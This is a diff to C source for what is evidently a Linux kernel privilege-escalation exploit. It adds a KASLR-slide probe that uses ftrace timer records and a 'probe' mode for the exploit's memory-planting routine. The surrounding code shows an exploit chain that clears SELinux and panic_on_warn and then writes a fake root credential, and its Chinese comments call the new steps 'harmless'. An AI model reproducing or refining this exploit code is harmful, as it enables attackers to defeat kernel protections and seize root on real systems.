@@ -917,6 +917,81 @@ static int write_ksu_script(void)
     return rc;
 }
 
+/*
+ * 轻量探针：只为拿到 KASLR slide。
+ *
+ * 为什么需要它：stage 顺序要求先清 selinux 和 panic_on_warn，再写 fake cred，
+ * 而 g_slide 原本是第一次 run_plant 内部算出来的 —— 顺序一调，前面两步就没
+ * slide 可用，日志表现为 `no KASLR slide`。
+ *
+ * 探针本身完全无害：fork 一个子进程，让它创建 8 个 SIGEV_NONE 的 timer，
+ * 父进程从 ftrace 里读 do_timer_create 的调用点算 slide。不碰任何内核状态。
+ */
+static int probe_slide(unsigned char *raw, unsigned long long *out_slide)
+{
+    int go_p[2];
+    pid_t c;
+    unsigned long long site = 0;
+    unsigned long long ptrs[8];
+
+    if (!STATIC_TIMER_SITE)
+        return -1;
+    if (pipe(go_p))
+        return -1;
+    c = fork();
+    if (c < 0)
+    {
+        close(go_p[0]);
+        close(go_p[1]);
+        return -1;
+    }
+    if (c == 0)
+    {
+        char b;
+        timer_t t;
+        struct sigevent ev;
+
+        close(go_p[1]);
+        pin(g_cpu);
+        memset(&ev, 0, sizeof(ev));
+        ev.sigev_notify = SIGEV_NONE;
+        if (read(go_p[0], &b, 1) != 1) /* 等父进程先 tracing_on */
+            _exit(1);
+        for (int i = 0; i < 8; i++)
+            if (timer_create(CLOCK_THREAD_CPUTIME_ID, &ev, &t))
+                break;
+        _exit(0);
+    }
+    close(go_p[0]);
+    trace_start(); /* 先开 trace 再放子进程，记录才不会漏 */
+    if (write(go_p[1], "g", 1) != 1)
+        logf("[!] slide probe go failed\n");
+    close(go_p[1]);
+    /*
+     * 最多试 3 轮、逐 CPU 找：pin 理论上保证记录落在 g_cpu，但系统忙时
+     * 子进程可能被调度到别处。
+     */
+    for (int tries = 0; tries < 3 && !site; tries++)
+    {
+        usleep(3000);
+        for (int cpu = 0; cpu < 8 && !site; cpu++)
+        {
+            long m = read_cpu(cpu, raw, 4u << 20);
+
+            if (m > 0)
+                (void)scan_timer_allocs(raw, (size_t)m, (int)c, ptrs, 8,
+                                        &site);
+        }
+    }
+    kill(c, SIGKILL);
+    waitpid(c, NULL, 0);
+    trace_stop();
+    if (!site)
+        return -1;
+    *out_slide = site - STATIC_TIMER_SITE;
+    return (*out_slide & 0x1fffffULL) ? -2 : 0;
+}
+
 static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
@@ -1398,7 +1473,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
             waitpid(T, NULL, 0);
             return;
         }
-        if (mode == 2)
+        if (mode == 3)
+        {
+            /*
+             * probe：零写到自己这一页（page + 0x800），纯粹为了在 run_plant
+             * 内部把 g_slide 算出来。写入目标不可达任何内核状态，
+             * parent=0 也让 timerqueue 的 leftmost 归 NULL，完全无害。
+             */
+            unsigned long long page = V & ~0x1fffULL;
+
+            build_payload(payload, off, 0, page + 0x800);
+            logf("[+] plant%d probe off=%#zx (slide calibration)\n", tag, off);
+        }
+        else if (mode == 2)
         {
             unsigned long long page = V & ~0x1fffULL;
             unsigned long long *c = (unsigned long long *)(payload + off);
@@ -2082,6 +2169,29 @@ int main(int argc, char **argv)
          * target; the fake cred's full CAP_SETUID and euid 0 make that
          * irrelevant for the fork/exec handoff.
          */
+        if (!g_slide)
+        {
+            int rc = probe_slide(raw, &g_slide);
+
+            if (rc == 0)
+                logf("[+] slide=%#llx (probe)\n", g_slide);
+            else
+            {
+                /*
+                 * 探针失败时回退到完整 plant：run_plant 内部也会算 slide。
+                 * 用一个零写目标把它跑起来，写的是我们自己的页，无害。
+                 */
+                struct plant_res pr;
+                int a;
+
+                g_slide = 0;
+                memset(&pr, 0, sizeof(pr));
+                for (a = 0; a < 3 && !g_slide; a++)
+                    run_plant(0, a + 1, 3, &pr, raw);
+                if (g_slide)
+                    logf("[+] slide=%#llx (probe fallback)\n", g_slide);
+            }
+        }
         if (!g_slide)
             park_forever("no KASLR slide");
         /*
